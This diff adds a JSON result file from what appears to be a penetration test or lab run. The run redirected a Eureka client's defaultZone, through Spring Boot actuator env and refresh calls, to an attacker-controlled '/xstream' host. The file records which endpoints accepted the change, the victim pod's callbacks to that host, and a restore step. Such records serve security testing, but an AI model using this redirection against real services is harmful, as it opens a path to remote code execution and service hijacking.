@@ -1,0 +1,160 @@
+{
+  "key": "eureka.client.serviceUrl.defaultZone",
+  "original": "http://eureka-server:8761/eureka/",
+  "attacker_zone": "http://10.233.69.79:8081/xstream",
+  "gateway_env_status": 405,
+  "gateway_refresh_status": 200,
+  "member_env_status": 200,
+  "member_refresh_status": 200,
+  "callbacks": [
+    {
+      "ts": "2026-12-03T09:44:13.109Z",
+      "command": "GET /xstream/apps/ HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)",
+        "Accept-Encoding": "gzip,deflate"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:44:13.153Z",
+      "command": "POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Accept-Encoding": "gzip",
+        "Content-Type": "application/json",
+        "Content-Length": "1026",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:44:13.156Z",
+      "command": "POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Accept-Encoding": "gzip",
+        "Content-Type": "application/json",
+        "Content-Length": "1026",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:44:43.123Z",
+      "command": "PUT /xstream/apps/MODULE-SVC-MEMBER/module-svc-member-86968548bb-nx7h8:module-svc-member:8080?status=UP&lastDirtyTimestamp=1796291053118 HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Content-Length": "0",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)",
+        "Accept-Encoding": "gzip,deflate"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:44:43.125Z",
+      "command": "POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Accept-Encoding": "gzip",
+        "Content-Type": "application/json",
+        "Content-Length": "1026",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:44:43.126Z",
+      "command": "GET /xstream/apps/ HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)",
+        "Accept-Encoding": "gzip,deflate"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:44:43.158Z",
+      "command": "POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Accept-Encoding": "gzip",
+        "Content-Type": "application/json",
+        "Content-Length": "1026",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:45:13.129Z",
+      "command": "PUT /xstream/apps/MODULE-SVC-MEMBER/module-svc-member-86968548bb-nx7h8:module-svc-member:8080?status=UP&lastDirtyTimestamp=1796291083124 HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Content-Length": "0",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)",
+        "Accept-Encoding": "gzip,deflate"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:45:13.132Z",
+      "command": "POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Accept-Encoding": "gzip",
+        "Content-Type": "application/json",
+        "Content-Length": "1026",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:45:13.140Z",
+      "command": "GET /xstream/apps/ HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)",
+        "Accept-Encoding": "gzip,deflate"
+      }
+    },
+    {
+      "ts": "2026-12-03T09:45:13.162Z",
+      "command": "POST /xstream/apps/MODULE-SVC-MEMBER HTTP/1.1",
+      "client": "10.233.69.91",
+      "headers": {
+        "Accept": "application/json, application/*+json",
+        "Accept-Encoding": "gzip",
+        "Content-Type": "application/json",
+        "Content-Length": "1026",
+        "Host": "10.233.69.79:8081",
+        "Connection": "Keep-Alive",
+        "User-Agent": "Apache-HttpClient/4.5.14 (Java/11.0.33.1)"
+      }
+    }
+  ],
+  "restore_env_status": 200,
+  "restore_refresh_status": 200,
+  "member_left_registry": false
+}
